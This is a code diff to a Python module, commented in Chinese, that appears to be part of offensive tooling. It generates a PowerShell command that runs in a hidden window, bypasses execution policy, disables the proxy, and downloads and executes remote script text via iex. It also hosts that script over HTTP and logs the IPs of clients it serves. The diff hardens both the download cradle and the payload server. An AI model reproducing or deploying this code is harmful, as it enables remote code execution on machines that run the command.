@@ -6,6 +6,8 @@
 所以这里只抽公共部分，具体响应由子类或回调实现。
 """
 
+import socket
+import sys
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from threading import Event, RLock, Thread, Timer
 from time import monotonic, sleep
@@ -31,8 +33,9 @@ def powershell_download_command(url):
         str: 隐藏窗口运行 PowerShell 并立即执行脚本文本的命令。
     """
     return (
-        "powershell -w hidden -ExecutionPolicy Bypass -c "
-        "\"IEX((New-Object Net.WebClient).DownloadString('%s'))\"" % url
+        "powershell -w hidden -ep Bypass -c "
+        '"$c=[Net.WebClient]::new();$c.Proxy=$null;'
+        "iex($c.DownloadString('%s'))\"" % url
     )
 
 
@@ -52,7 +55,9 @@ def get_hosted_server(registry, lock, match, factory):
     """
     with lock:
         registry[:] = [item for item in registry if not item.closed]
-        for item in registry:
+        # 遍历副本：命中的旧服务可能在续期时关闭并从列表移除，直接遍历
+        # 原列表会跳过紧随其后的可复用服务。
+        for item in list(registry):
             if match(item):
                 touch = getattr(item, "touch", None)
                 if touch is not None:
@@ -87,6 +92,17 @@ def wait_for_hosted_server(registry, lock, timeout, expected=1):
     with lock:
         server = next((item for item in reversed(registry) if not item.closed), None)
     return server is not None and server.wait(timeout, expected)
+
+
+class _HostingHTTPServer(ThreadingHTTPServer):
+    """Windows 上与原生服务一致独占端口；其他系统沿用标准复用行为。"""
+
+    allow_reuse_address = sys.platform != "win32"
+
+    def server_bind(self):
+        if self.allow_reuse_address is False and hasattr(socket, "SO_EXCLUSIVEADDRUSE"):
+            self.socket.setsockopt(socket.SOL_SOCKET, socket.SO_EXCLUSIVEADDRUSE, 1)
+        super().server_bind()
 
 
 class _RequestHandler(BaseHTTPRequestHandler):
@@ -128,7 +144,7 @@ class HostedHttpServer:
         self._timer = None
         self._started = False
         self._lifecycle_lock = RLock()
-        self._httpd = ThreadingHTTPServer((bind_host, port), _RequestHandler)
+        self._httpd = _HostingHTTPServer((bind_host, port), _RequestHandler)
         # BaseHTTPRequestHandler 通过 self.server.owner 找到真正的服务对象。
         self._httpd.owner = self
         self._httpd.daemon_threads = True
@@ -327,11 +343,14 @@ class ScriptHttpServer(HostedHttpServer):
         if self.path and request_path != self.path:
             request.send_error(404)
             return
+        # 固定局部引用：发送头和正文必须来自同一份快照，避免 set_body 竞态。
+        body = self.body
         request.send_response(200)
         request.send_header("Content-Type", "text/plain; charset=utf-8")
-        request.send_header("Content-Length", str(len(self.body)))
+        request.send_header("Content-Length", str(len(body)))
+        request.send_header("Cache-Control", "no-store")
         request.end_headers()
-        request.wfile.write(self.body)
+        request.wfile.write(body)
         self._served_ips.add(request.client_address[0])
         self.served.set()
 
